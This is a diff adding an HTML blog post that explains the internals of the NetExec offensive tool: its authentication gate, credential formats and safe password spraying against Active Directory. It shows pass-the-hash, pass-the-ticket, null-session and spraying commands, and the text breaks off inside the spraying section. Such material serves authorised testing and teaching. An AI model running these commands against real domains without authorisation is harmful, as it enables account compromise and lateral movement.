@@ -1,0 +1,600 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; base-uri 'self'; form-action 'self'; object-src 'none'; script-src 'self' https://static.cloudflareinsights.com; style-src 'self' 'unsafe-inline'; font-src 'self'; img-src 'self' data:; connect-src 'self' https://cloudflareinsights.com; worker-src 'self' blob:;">
+<meta name="referrer" content="strict-origin-when-cross-origin">
+<style>.writeup-back-link:hover{transform:translateX(-2px);background:rgba(26,26,24,1)!important;}</style>
+<title>NetExec, Past the Cheatsheet — S. Markakis</title>
+<meta name="description" content="Every blog has a NetExec cheatsheet. This one is about the parts they skip: how the protocol/module/database architecture actually works, what --threads 256 does and does not parallelise, how to rank credential-dumping by noise, and the two places I patched the tool in my own fork.">
+<meta property="og:title" content="NetExec, Past the Cheatsheet — S. Markakis">
+<meta property="og:description" content="Every blog has a NetExec cheatsheet. This one is about the parts they skip: how the protocol/module/database architecture actually works, what --threads 256 does and does not parallelise, how to rank credential-dumping by noise, and the two places I patched the tool in my own fork.">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://s-markakis.github.io/writeups/netexec-past-the-cheatsheet.html">
+<meta property="og:image" content="https://s-markakis.github.io/writeups/assets/og/netexec-past-the-cheatsheet.png">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://s-markakis.github.io/writeups/assets/og/netexec-past-the-cheatsheet.png">
+<link rel="canonical" href="https://s-markakis.github.io/writeups/netexec-past-the-cheatsheet.html">
+
+<link rel="stylesheet" href="../fonts/inter.css">
+<link rel="stylesheet" href="../fonts/display.css">
+<link rel="stylesheet" href="../style.css">
+<style>
+  :root{--bg:#f0efe9;--card:#fff;--code-bg:#e8e6e0;--term-bg:#e8e6e0;--rule:#e0deda;--body:#5e5a52;--mid:#0f0f0f;--head:#0f0f0f;--accent:#c63d1f;--gotcha:#c08020;--defender:#3a5a78;--font-disp:'Barlow Condensed',sans-serif;--font-body:'Inter',-apple-system,sans-serif;--font-mono:'JetBrains Mono',monospace;}
+  *,*::before,*::after{box-sizing:border-box;margin:0;padding:0;}
+  html{font-size:16px;background:var(--bg);color:var(--body);}
+  body{font-family:var(--font-body);font-weight:400;line-height:1.7;background:var(--bg);min-height:100vh;}
+  a{color:var(--accent);text-decoration:none;}a:hover{text-decoration:underline;}
+  .wrap{position:relative;z-index:1;width:100%;max-width:760px;margin:0 auto;padding:3rem 1.5rem 5rem;}
+  .post-meta{font-size:.78rem;letter-spacing:.06em;text-transform:uppercase;color:var(--body);margin-bottom:.8rem;}
+  .post-meta span{color:var(--accent);font-weight:600;}
+  h1.post-title{font-family:var(--font-disp);font-weight:900;font-size:3rem;line-height:1.05;color:var(--head);text-transform:uppercase;letter-spacing:.02em;margin-bottom:1rem;}
+  .post-subtitle{font-size:1.05rem;color:var(--mid);font-weight:400;margin-bottom:1.4rem;line-height:1.5;}
+  .tags{display:flex;flex-wrap:wrap;gap:.4rem;margin-bottom:2rem;}
+  .tag{font-family:var(--font-body);font-weight:600;font-size:.7rem;letter-spacing:.06em;text-transform:uppercase;border:1px solid var(--head);border-radius:999px;padding:.18em .75em;color:var(--mid);}
+  hr.title-rule{border:none;border-top:1px solid var(--rule);margin-bottom:2rem;}
+  .thesis-card{background:var(--card);border-radius:6px;border-left:3px solid var(--accent);padding:1.6rem 1.8rem;margin-bottom:2.6rem;}
+  .thesis-card p{color:var(--mid);font-size:.98rem;line-height:1.7;}
+  .thesis-card p+p{margin-top:.8rem;}
+  .prereqs-label{font-family:var(--font-disp);font-weight:700;font-size:.8rem;letter-spacing:.1em;text-transform:uppercase;color:var(--accent);margin-top:1.2rem;margin-bottom:.5rem;}
+  .prereqs-list{list-style:none;padding:0;}
+  .prereqs-list li{font-size:.88rem;color:var(--mid);padding:.15rem 0 .15rem 1rem;position:relative;}
+  .prereqs-list li::before{content:"\203A";position:absolute;left:0;color:var(--accent);font-weight:700;}
+  .section-num{font-family:var(--font-disp);font-weight:700;font-size:.82rem;letter-spacing:.14em;text-transform:uppercase;color:var(--accent);margin-bottom:.2rem;margin-top:2.8rem;}
+  h2.section-title{font-family:var(--font-disp);font-weight:800;font-size:1.9rem;color:var(--head);text-transform:uppercase;letter-spacing:.03em;line-height:1.1;margin-bottom:.5rem;}
+  .section-thesis{font-style:italic;color:var(--mid);font-size:.95rem;margin-bottom:1.4rem;line-height:1.6;border-bottom:1px solid var(--rule);padding-bottom:.8rem;}
+  h3.sub{font-family:var(--font-disp);font-weight:700;font-size:1.15rem;color:var(--mid);text-transform:uppercase;letter-spacing:.06em;margin:1.6rem 0 .5rem;}
+  p{margin-bottom:1rem;color:var(--body);font-size:.96rem;}
+  strong{color:var(--mid);font-weight:600;}
+  ul.body-list,ol.body-list{margin:0 0 1rem 1.3rem;}
+  ul.body-list li,ol.body-list li{font-size:.94rem;color:var(--body);margin-bottom:.4rem;line-height:1.55;}
+  .term-wrap{background:var(--term-bg);border-radius:5px;border:1px solid var(--rule);margin:1.2rem 0;overflow-x:auto;}
+  .term-label{font-family:var(--font-disp);font-weight:700;font-size:.7rem;letter-spacing:.1em;text-transform:uppercase;color:var(--body);background:var(--rule);padding:.3rem .9rem;display:block;border-bottom:1px solid var(--rule);}
+  pre.term{font-family:var(--font-mono);font-size:.82rem;line-height:1.75;padding:1rem 1.2rem;white-space:pre;color:var(--mid);background:none;border:none;margin:0;}
+  span.pc{color:var(--accent);font-weight:500;}
+  span.out{color:var(--mid);}
+  span.cmt{color:var(--body);font-style:italic;}
+  span.key{color:var(--accent);font-weight:600;font-style:normal;}
+  code{font-family:var(--font-mono);font-size:.82em;background:var(--code-bg);border:1px solid var(--rule);border-radius:3px;padding:.1em .4em;color:var(--mid);}
+  .callout{border-radius:5px;padding:1rem 1.2rem;margin:1.4rem 0;font-size:.9rem;}
+  .callout-label{font-family:var(--font-disp);font-weight:700;font-size:.72rem;letter-spacing:.12em;text-transform:uppercase;display:block;margin-bottom:.4rem;}
+  .callout p{margin:0;font-size:.9rem;}
+  .callout p+p{margin-top:.5rem;}
+  .gotcha{background:var(--card);border-left:3px solid var(--gotcha);}
+  .gotcha .callout-label{color:var(--gotcha);}
+  .didnt-work{background:var(--code-bg);border-left:3px solid var(--rule);}
+  .didnt-work .callout-label{color:var(--body);}
+  .defender{background:var(--card);border-left:3px solid var(--defender);}
+  .defender .callout-label{color:var(--defender);}
+  .diagram-wrap{margin:1.6rem 0;border-radius:6px;border:1px solid var(--rule);overflow:hidden;background:var(--card);}
+  .diagram-wrap svg{display:block;width:100%;height:auto;}
+  kbd{display:inline-block;font-family:var(--font-mono);font-size:.75em;background:var(--head);color:#eae8e3;border-radius:4px;padding:.1em .5em;margin:0 .1em;font-weight:500;letter-spacing:.02em;}
+  .cheat{width:100%;border-collapse:collapse;margin:1.2rem 0;font-size:.85rem;}
+  .cheat th{font-family:var(--font-disp);font-weight:700;font-size:.72rem;letter-spacing:.1em;text-transform:uppercase;background:var(--rule);color:var(--mid);padding:.4rem .8rem;text-align:left;}
+  .cheat td{padding:.4rem .8rem;border-bottom:1px solid var(--rule);vertical-align:top;}
+  .cheat tr:nth-child(even) td{background:var(--card);}
+  .cheat td:first-child{font-family:var(--font-mono);font-size:.8rem;color:var(--accent);white-space:nowrap;}
+  .cheat td:last-child{color:var(--body);font-size:.82rem;}
+  .safe-badge{display:inline-block;font-family:var(--font-disp);font-weight:700;font-size:.65rem;letter-spacing:.1em;text-transform:uppercase;background:#3a5a78;color:#fff;border-radius:3px;padding:.1em .5em;margin-left:.4rem;vertical-align:middle;}
+  .danger-badge{display:inline-block;font-family:var(--font-disp);font-weight:700;font-size:.65rem;letter-spacing:.1em;text-transform:uppercase;background:var(--accent);color:#fff;border-radius:3px;padding:.1em .5em;margin-left:.4rem;vertical-align:middle;}
+  .takeaways{background:var(--card);border-radius:6px;padding:1.6rem 1.8rem;margin:2.4rem 0;}
+  .takeaways-title{font-family:var(--font-disp);font-weight:800;font-size:1.1rem;letter-spacing:.08em;text-transform:uppercase;color:var(--head);margin-bottom:1rem;}
+  .takeaways ol{padding-left:1.4rem;}
+  .takeaways li{font-size:.92rem;color:var(--mid);margin-bottom:.55rem;line-height:1.55;}
+  .cta-card{background:var(--card);border-radius:6px;border-top:3px solid var(--accent);padding:1.8rem 2rem;margin-top:2.8rem;text-align:center;}
+  .cta-card h3{font-family:var(--font-disp);font-weight:800;font-size:1.5rem;text-transform:uppercase;letter-spacing:.04em;color:var(--head);margin-bottom:.6rem;}
+  .cta-card p{font-size:.93rem;color:var(--mid);max-width:520px;margin:0 auto 1.2rem;}
+  .cta-btn{display:inline-block;background:var(--accent);color:#fff;font-family:var(--font-disp);font-weight:700;font-size:.85rem;letter-spacing:.1em;text-transform:uppercase;padding:.65em 1.8em;border-radius:4px;transition:opacity .15s;}
+  .cta-btn:hover{opacity:.88;text-decoration:none;}
+  footer{border-top:1px solid var(--rule);margin-top:4rem;padding:1.2rem 1.5rem;display:flex;justify-content:space-between;align-items:center;font-size:.78rem;color:var(--body);letter-spacing:.04em;}
+  footer a{color:var(--body);}footer a:hover{color:var(--accent);}
+</style>
+<script src="../js/theme.js"></script>
+<style>
+  body.dark {
+    --bg:#0f0f0f; --card:#1a1a1a; --code-bg:#161616; --term-bg:#161616; --rule:#2a2a2a;
+    --body:#959086; --mid:#f4f3ef; --head:#f4f3ef; --accent:#c63d1f;
+    --gotcha:#d9a441; --defender:#6f9fc9;
+  }
+</style>
+<script id="sp1r4-jsonld" type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "NetExec, Past the Cheatsheet",
+  "description": "Every blog has a NetExec cheatsheet. This one is about the parts they skip: how the protocol/module/database architecture actually works, what --threads 256 does and does not parallelise, how to rank credential-dumping by noise, and the two places I patched the tool in my own fork.",
+  "datePublished": "2026-11-25",
+  "dateModified": "2026-11-25",
+  "author": {
+    "@type": "Person",
+    "name": "S. Markakis",
+    "url": "https://s-markakis.github.io/"
+  },
+  "publisher": {
+    "@type": "Person",
+    "name": "S. Markakis",
+    "url": "https://s-markakis.github.io/"
+  },
+  "url": "https://s-markakis.github.io/writeups/netexec-past-the-cheatsheet.html",
+  "image": "https://s-markakis.github.io/writeups/assets/og/netexec-past-the-cheatsheet.png",
+  "keywords": [
+    "offensive",
+    "active-directory",
+    "tooling"
+  ],
+  "mainEntityOfPage": {
+    "@type": "WebPage",
+    "@id": "https://s-markakis.github.io/blog.html#netexec-past-the-cheatsheet"
+  },
+  "timeRequired": "PT22M"
+}
+</script>
+</head>
+<body class="has-nav">
+<nav id="site-nav"></nav>
+<a href="../blog.html" class="writeup-back-link" style="position:fixed;top:66px;left:18px;z-index:51;display:inline-flex;align-items:center;gap:8px;padding:8px 14px;background:rgba(26,26,24,0.92);color:#eae8e3;font-family:'Inter',-apple-system,sans-serif;font-size:12px;font-weight:500;letter-spacing:0.04em;text-decoration:none;border-radius:4px;border:0.5px solid rgba(234,232,227,0.15);backdrop-filter:blur(8px);transition:transform 0.18s,background 0.18s;"><svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="19" y1="12" x2="5" y2="12"/><polyline points="12 19 5 12 12 5"/></svg>Back to blog</a>
+
+<div class="wrap">
+
+  <p class="post-meta"><span>Offensive / Active Directory</span> &nbsp;·&nbsp; Tooling Internals &nbsp;·&nbsp; November 2026</p>
+  <h1 class="post-title">NetExec,<br>Past the Cheatsheet</h1>
+  <p class="post-subtitle">Every blog has a NetExec one-liner table. None of them tell you that <code>--threads 256</code> does not parallelise the one thing you care about, that a VSS NTDS dump writes to disk on the DC while a DRSUAPI one impersonates a domain controller, or that the tool ships a shared database most operators never open. This is the model underneath the flags — including the two places I went in and changed it.</p>
+  <div class="tags">
+    <span class="tag">NetExec</span>
+    <span class="tag">nxc</span>
+    <span class="tag">SMB</span>
+    <span class="tag">LDAP</span>
+    <span class="tag">Kerberos</span>
+    <span class="tag">OPSEC</span>
+    <span class="tag">Tooling</span>
+  </div>
+  <hr class="title-rule">
+
+  <div class="thesis-card">
+    <p>NetExec (<code>nxc</code>, the maintained successor to CrackMapExec) is the default swiss-army knife for a Windows estate. The cheatsheets cover the surface: a protocol, a target, a credential, an action. They are fine, and I will not reprint one.</p>
+    <p>What they skip is the part that decides whether a run is fast and quiet or slow and loud: the execution model. This post works through the architecture — the one authenticated session, the serialised auth gate, the noise ranking of each dump method, and the database that turns a scan into state — and marks every flag as verified against the current tool. Two sections are about changes I made to that model in <a href="https://github.com/Pennyw0rth/NetExec">my own fork</a>, because they are the clearest way to explain why the stock behaviour is what it is.</p>
+    <div class="prereqs-label">Assumed</div>
+    <ul class="prereqs-list">
+      <li>You are comfortable in an authorised AD engagement and know impacket by name</li>
+      <li>SMB / LDAP / Kerberos are concepts, not acronyms, to you</li>
+      <li>A lab domain controller to run the destructive examples against — not a client's</li>
+    </ul>
+  </div>
+
+  <!-- 01 -->
+  <p class="section-num">01</p>
+  <h2 class="section-title">The Shape of Every Command</h2>
+  <p class="section-thesis"><em>Protocol, target, credential, action. Everything nxc does is a point in that four-axis space, and the protocol you pick decides the rest.</em></p>
+
+  <p>nxc is not one tool; it is a set of <strong>protocol handlers</strong> that share a credential model, a module system and a database. The invocation is always the same shape:</p>
+
+  <div class="term-wrap">
+    <span class="term-label">The grammar</span>
+    <pre class="term">nxc <span class="key">&lt;protocol&gt;</span> <span class="key">&lt;target&gt;</span> <span class="key">&lt;credential&gt;</span> <span class="key">&lt;action&gt;</span>
+<span class="cmt"># protocol : smb ldap winrm mssql rdp ssh ftp vnc wmi nfs</span>
+<span class="cmt"># target   : an IP, a CIDR, a range, a hostname, or a file of them</span>
+<span class="cmt"># credential: -u/-p, -u/-H (hash), -k (kerberos), or nothing (null/anon)</span>
+<span class="cmt"># action   : built-in enumeration flags, a --dump flag, or -M &lt;module&gt;</span></pre>
+  </div>
+
+  <p>The ten protocols are not equal citizens. <code>smb</code> and <code>ldap</code> carry almost everything interesting in a domain; <code>winrm</code>, <code>mssql</code> and <code>wmi</code> are execution surfaces; <code>ssh</code>, <code>ftp</code>, <code>rdp</code>, <code>vnc</code> and <code>nfs</code> are there for the mixed estate you actually find on site. Pick the wrong protocol for a task and you either get nothing or you get it loudly.</p>
+
+  <p>The single most useful thing to internalise: <strong>per target, nxc authenticates once and reuses that session.</strong> A run with a module does not log in, run the module, log in again. The protocol flow establishes one authenticated context and hands it to the enumeration and to the module. That is why a module can assume it is already authenticated, and it is why the cost of a run is dominated by the login step, not the work after it — which is the whole of the next section.</p>
+
+  <div class="diagram-wrap">
+    <svg viewBox="0 0 720 300" role="img" aria-label="One nxc invocation fans out across targets; each target authenticates once, and that single session feeds enumeration, modules and credential dumps, all of which write back to the shared nxc database">
+      <rect x="0" y="0" width="720" height="300" style="fill:var(--card);"/>
+      <text x="20" y="28" style="font-family:var(--font-body),sans-serif;font-size:12px;font-weight:700;fill:var(--mid);">One login per host, reused for everything after it</text>
+
+      <rect x="24" y="52" width="150" height="40" rx="5" style="fill:var(--accent);fill-opacity:.14;stroke:var(--accent);stroke-width:1.4;"/>
+      <text x="99" y="77" style="font-family:var(--font-mono),monospace;font-size:11px;fill:var(--mid);text-anchor:middle;">nxc smb targets</text>
+
+      <line x1="174" y1="72" x2="214" y2="72" style="stroke:var(--body);stroke-width:1.4;"/>
+      <line x1="194" y1="72" x2="194" y2="128" style="stroke:var(--body);stroke-width:1.4;"/>
+      <line x1="194" y1="128" x2="214" y2="128" style="stroke:var(--body);stroke-width:1.4;"/>
+      <line x1="194" y1="184" x2="194" y2="72" style="stroke:var(--body);stroke-width:1.4;"/>
+      <line x1="194" y1="184" x2="214" y2="184" style="stroke:var(--body);stroke-width:1.4;"/>
+
+      <rect x="214" y="52" width="150" height="40" rx="5" style="fill:var(--body);fill-opacity:.12;stroke:var(--body);stroke-width:1.2;"/>
+      <text x="289" y="77" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">host A &#8594; 1 session</text>
+      <rect x="214" y="108" width="150" height="40" rx="5" style="fill:var(--body);fill-opacity:.12;stroke:var(--body);stroke-width:1.2;"/>
+      <text x="289" y="133" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">host B &#8594; 1 session</text>
+      <rect x="214" y="164" width="150" height="40" rx="5" style="fill:var(--body);fill-opacity:.12;stroke:var(--body);stroke-width:1.2;"/>
+      <text x="289" y="189" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">host C &#8594; 1 session</text>
+
+      <line x1="364" y1="128" x2="404" y2="72" style="stroke:var(--body);stroke-width:1.2;"/>
+      <line x1="364" y1="128" x2="404" y2="128" style="stroke:var(--body);stroke-width:1.2;"/>
+      <line x1="364" y1="128" x2="404" y2="184" style="stroke:var(--body);stroke-width:1.2;"/>
+
+      <rect x="404" y="52" width="130" height="40" rx="5" style="fill:var(--defender);fill-opacity:.16;stroke:var(--defender);stroke-width:1.2;"/>
+      <text x="469" y="77" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">enumeration</text>
+      <rect x="404" y="108" width="130" height="40" rx="5" style="fill:var(--defender);fill-opacity:.16;stroke:var(--defender);stroke-width:1.2;"/>
+      <text x="469" y="133" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">-M module</text>
+      <rect x="404" y="164" width="130" height="40" rx="5" style="fill:var(--defender);fill-opacity:.16;stroke:var(--defender);stroke-width:1.2;"/>
+      <text x="469" y="189" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">--dump</text>
+
+      <line x1="534" y1="72" x2="574" y2="128" style="stroke:var(--body);stroke-width:1.2;"/>
+      <line x1="534" y1="128" x2="574" y2="128" style="stroke:var(--body);stroke-width:1.2;"/>
+      <line x1="534" y1="184" x2="574" y2="128" style="stroke:var(--body);stroke-width:1.2;"/>
+
+      <rect x="574" y="106" width="122" height="46" rx="5" style="fill:var(--accent);fill-opacity:.14;stroke:var(--accent);stroke-width:1.4;"/>
+      <text x="635" y="126" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">~/.nxc</text>
+      <text x="635" y="140" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">database</text>
+
+      <text x="360" y="250" style="font-family:var(--font-body),sans-serif;font-size:11px;fill:var(--body);text-anchor:middle;">The session is the expensive thing. Enumeration, modules and dumps are cheap by comparison &#8212;</text>
+      <text x="360" y="270" style="font-family:var(--font-body),sans-serif;font-size:11px;fill:var(--accent);text-anchor:middle;font-weight:700;">so whatever gates the login gates the whole run.</text>
+    </svg>
+  </div>
+
+  <!-- 02 -->
+  <p class="section-num">02</p>
+  <h2 class="section-title">The Threads Lie</h2>
+  <p class="section-thesis"><em>--threads 256 is real, but it does not parallelise authentication. Every login in a run passes through a single global gate, by design — and that design is correct more often than it looks.</em></p>
+
+  <p>Point nxc at a thousand hosts with <code>--threads 256</code> and watch the output: it does not arrive 256 at a time. The threads are real and they do parallelise the work <em>after</em> login — enumeration, the module body, the disconnect — but the authentication step itself is serialised behind a single module-global <code>BoundedSemaphore(1)</code> in <code>nxc/connection.py</code>. One login completes before the next begins, for the entire run, across every thread.</p>
+
+  <p>This is not a bug and it is worth understanding before you reach for a way around it. <strong>Serialising auth is the safe default in a password context.</strong> The moment you fan out authentication in parallel, you lose control of how many failed logins hit a single account before the domain's lockout observation window notices. One gate means the fail-limit counters are meaningful and a spray cannot accidentally lock half the directory in a burst. The cost of that safety is that a <em>single-credential validity sweep</em> — one user, one hash, ten thousand hosts, no lockout risk because every attempt is the same valid secret — runs one host at a time for no benefit.</p>
+
+  <div class="diagram-wrap">
+    <svg viewBox="0 0 720 260" role="img" aria-label="Left: 256 threads all funnel through a single auth semaphore, so logins happen one at a time. Right: for an unambiguous single-credential sweep the gate is widened, and logins proceed in parallel.">
+      <rect x="0" y="0" width="720" height="260" style="fill:var(--card);"/>
+      <text x="20" y="26" style="font-family:var(--font-body),sans-serif;font-size:12px;font-weight:700;fill:var(--mid);">Same 256 threads, two different gate widths</text>
+
+      <text x="30" y="56" style="font-family:var(--font-body),sans-serif;font-size:11px;font-weight:700;fill:var(--body);">Stock: one gate, spray-safe</text>
+      <rect x="30" y="70" width="40" height="20" rx="3" style="fill:var(--body);fill-opacity:.15;stroke:var(--body);stroke-width:1;"/>
+      <rect x="30" y="96" width="40" height="20" rx="3" style="fill:var(--body);fill-opacity:.15;stroke:var(--body);stroke-width:1;"/>
+      <rect x="30" y="122" width="40" height="20" rx="3" style="fill:var(--body);fill-opacity:.15;stroke:var(--body);stroke-width:1;"/>
+      <rect x="30" y="148" width="40" height="20" rx="3" style="fill:var(--body);fill-opacity:.15;stroke:var(--body);stroke-width:1;"/>
+      <text x="50" y="186" style="font-family:var(--font-mono),monospace;font-size:9px;fill:var(--body);text-anchor:middle;">256 threads</text>
+      <line x1="70" y1="80" x2="150" y2="118" style="stroke:var(--body);stroke-width:1;"/>
+      <line x1="70" y1="106" x2="150" y2="118" style="stroke:var(--body);stroke-width:1;"/>
+      <line x1="70" y1="132" x2="150" y2="118" style="stroke:var(--body);stroke-width:1;"/>
+      <line x1="70" y1="158" x2="150" y2="118" style="stroke:var(--body);stroke-width:1;"/>
+      <rect x="150" y="104" width="34" height="28" rx="3" style="fill:var(--accent);fill-opacity:.18;stroke:var(--accent);stroke-width:1.6;"/>
+      <text x="167" y="122" style="font-family:var(--font-mono),monospace;font-size:14px;fill:var(--accent);text-anchor:middle;font-weight:700;">1</text>
+      <line x1="184" y1="118" x2="250" y2="118" style="stroke:var(--accent);stroke-width:1.6;"/>
+      <text x="300" y="114" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">login &#8594;</text>
+      <text x="300" y="130" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">one at a time</text>
+
+      <line x1="368" y1="30" x2="368" y2="230" style="stroke:var(--rule);stroke-width:1;"/>
+
+      <text x="400" y="56" style="font-family:var(--font-body),sans-serif;font-size:11px;font-weight:700;fill:var(--body);">One user, one secret: widen the gate</text>
+      <rect x="400" y="70" width="40" height="20" rx="3" style="fill:var(--body);fill-opacity:.15;stroke:var(--body);stroke-width:1;"/>
+      <rect x="400" y="96" width="40" height="20" rx="3" style="fill:var(--body);fill-opacity:.15;stroke:var(--body);stroke-width:1;"/>
+      <rect x="400" y="122" width="40" height="20" rx="3" style="fill:var(--body);fill-opacity:.15;stroke:var(--body);stroke-width:1;"/>
+      <rect x="400" y="148" width="40" height="20" rx="3" style="fill:var(--body);fill-opacity:.15;stroke:var(--body);stroke-width:1;"/>
+      <line x1="440" y1="80" x2="520" y2="80" style="stroke:var(--defender);stroke-width:1.2;"/>
+      <line x1="440" y1="106" x2="520" y2="106" style="stroke:var(--defender);stroke-width:1.2;"/>
+      <line x1="440" y1="132" x2="520" y2="132" style="stroke:var(--defender);stroke-width:1.2;"/>
+      <line x1="440" y1="158" x2="520" y2="158" style="stroke:var(--defender);stroke-width:1.2;"/>
+      <rect x="520" y="72" width="22" height="94" rx="3" style="fill:var(--defender);fill-opacity:.18;stroke:var(--defender);stroke-width:1.6;"/>
+      <text x="531" y="124" style="font-family:var(--font-mono),monospace;font-size:12px;fill:var(--defender);text-anchor:middle;font-weight:700;">N</text>
+      <line x1="542" y1="80" x2="600" y2="80" style="stroke:var(--defender);stroke-width:1.2;"/>
+      <line x1="542" y1="106" x2="600" y2="106" style="stroke:var(--defender);stroke-width:1.2;"/>
+      <line x1="542" y1="132" x2="600" y2="132" style="stroke:var(--defender);stroke-width:1.2;"/>
+      <line x1="542" y1="158" x2="600" y2="158" style="stroke:var(--defender);stroke-width:1.2;"/>
+      <text x="650" y="114" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">logins &#8594;</text>
+      <text x="650" y="130" style="font-family:var(--font-mono),monospace;font-size:10px;fill:var(--mid);text-anchor:middle;">in parallel</text>
+
+      <text x="360" y="218" style="font-family:var(--font-body),sans-serif;font-size:10.5px;fill:var(--body);text-anchor:middle;">The gate stays at 1 for anything spray-shaped. It only widens when there is provably no account to lock.</text>
+    </svg>
+  </div>
+
+  <h3 class="sub">What I changed, and why it fails closed</h3>
+  <p>This is the first of two things I patched in my fork. The stock gate is a constant; I made it a function of the run. A new helper, <code>compute_auth_concurrency(args)</code>, decides the gate width <em>before</em> any thread starts, and it fails closed:</p>
+
+  <ul class="body-list">
+    <li>Width <strong>1</strong> — the stock behaviour — for anything that even looks like a spray: more than one user, more than one secret, a credential <em>file</em>, any <code>--*fail-limit</code> set, a <code>cred_id</code> from the database.</li>
+    <li>Width <strong>min(threads, 256)</strong> only for the one unambiguous case: a single user with a single secret, where every attempt is identical and valid and there is no account to lock.</li>
+    <li>An explicit <code>--auth-concurrency N</code> overrides the decision when you know better than the heuristic.</li>
+  </ul>
+
+  <p>The fail-limit counters are untouched — they already have their own lock — and the gate is sized once and rebound onto the module global so the existing <code>with sem:</code> sites pick it up with no other change. The point of writing it this way is the invariant: <strong>the tool must never become easier to lock a domain with than it was before.</strong> A heuristic that defaults to <em>fast</em> would be the wrong shape; this one defaults to <em>safe</em> and only earns speed when the inputs prove it is free.</p>
+
+  <div class="callout defender">
+    <span class="callout-label">Why this lives in a fork, not a PR</span>
+    <p>Upstream's contribution policy requires an accepted issue and human-written prose for any AI-assisted PR, which is the right call for a tool this widely trusted. For a private fork used on my own engagements the bar is lower and the feedback loop is immediate. The general lesson travels: when you widen a concurrency limit in offensive tooling, make the safe case the default and force the caller to opt into the dangerous one.</p>
+  </div>
+
+  <!-- 03 -->
+  <p class="section-num">03</p>
+  <h2 class="section-title">Credential Material</h2>
+  <p class="section-thesis"><em>Password, hash, ticket, or nothing. The credential axis is where pass-the-hash and pass-the-ticket stop being special cases and become just another flag.</em></p>
+
+  <p>nxc inherits impacket's credential model, so the four shapes you already use elsewhere are all first-class:</p>
+
+  <div class="term-wrap">
+    <span class="term-label">The four credential shapes (smb shown; identical on other protocols)</span>
+    <pre class="term"><span class="cmt"># password</span>
+nxc smb <span class="key">10.0.0.10</span> -u jdoe -p <span class="pc">'Summer2026!'</span>
+
+<span class="cmt"># pass-the-hash — NT hash, or full LM:NT</span>
+nxc smb <span class="key">10.0.0.10</span> -u jdoe -H <span class="pc">'aad3b4...:31d6cf...'</span>
+
+<span class="cmt"># pass-the-ticket — Kerberos from a ccache in KRB5CCNAME</span>
+export KRB5CCNAME=jdoe.ccache
+nxc smb <span class="key">dc01.corp.local</span> -k --use-kcache
+
+<span class="cmt"># null / anonymous — no credential at all</span>
+nxc smb <span class="key">10.0.0.10</span> -u <span class="pc">''</span> -p <span class="pc">''</span>
+
+<span class="cmt"># local account, not a domain one — do not touch the DC for auth</span>
+nxc smb <span class="key">10.0.0.10</span> -u Administrator -H <span class="pc">'...'</span> --local-auth</pre>
+  </div>
+
+  <p>Two markers in the output carry almost all the signal. <code>[+]</code> means the credential authenticated; <strong><code>(Pwn3d!)</code></strong> appended to it means the account has administrative rights on that host — on SMB, that it can reach the admin shares and therefore execute. A fleet sweep that prints <code>(Pwn3d!)</code> on forty boxes has just drawn your lateral-movement map in one line.</p>
+
+  <div class="callout gotcha">
+    <span class="callout-label">&#9888; Gotcha &#8212; --local-auth changes who you are asking</span>
+    <p>Without <code>--local-auth</code>, nxc authenticates the username against the domain, which means a wrong guess increments <code>badPwdCount</code> on a <em>domain</em> account and the DC sees every attempt. With <code>--local-auth</code> the credential is checked against the host's local SAM instead — different account database, different lockout policy, and the DC never hears about it. Spraying a reused local-admin hash across a subnet is a <code>--local-auth</code> job; forget the flag and you are spraying the domain by accident.</p>
+  </div>
+
+  <!-- 04 -->
+  <p class="section-num">04</p>
+  <h2 class="section-title">Spraying Without Locking the Domain</h2>
+  <p class="section-thesis"><em>Read the lockout policy first, pair your lists deliberately, and keep the auth gate at one. The flag that feels like a convenience, --continue-on-success, is the one that changes the risk profile.</em></p>
+
+  <p>Before a single spray attempt, read the policy you are about to test against. It is one authenticated query and it sets your entire budget:</p>
+
+  <div class="term-wrap">
+    <span class="term-label">Read the lockout policy before you spray <span class="safe-badge">Read-only</span></span>
+    <pre class="term"><span class="cmt"># one valid cred tells you the threshold, window and duration</span>
+nxc smb <span class="key">dc01.corp.local</span> -u jdoe -p <span class="pc">'...'</span> --pass-pol
+<span class="out">SMB  dc01  [+] Minimum password length: 7</span>
+<span class="out">SMB  dc01  [+] Account Lockout Threshold: 5</span>
+<span class="out">SMB  dc01  [+] Reset Account Lockout Counter: 30 minutes</span>
+<span class="out">SMB  dc01  [+] Locked Account Duration: 30 minutes</span></pre>
+  </div>
+
+  <p>Threshold 5, window 30 minutes means at most 4 attempts per account per 30 minutes if you want zero lockouts with a safety margin. That is the number that governs the spray, not nxc's threads. Now the spray itself, with the two flags that matter:</p>
+
+  <div class="term-wrap">
+    <span class="term-label">One password, every user, paired one-to-one</span>
+    <pre class="term"><span class="cmt"># --no-bruteforce pairs line N of the user file with line N of the pass file,</span>
+<span class="cmt"># instead of trying every user x every password (the default, cartesian).</span>
+nxc smb <span class="key">dc01.corp.local</span> -u users.txt -p <span class="pc">'Autumn2026!'</span> --no-bruteforce
+
+<span class="cmt"># by default nxc STOPS at the first valid login. keep going only when</span>
+<span class="cmt"># you deliberately want every valid pair, accepting the extra attempts:</span>
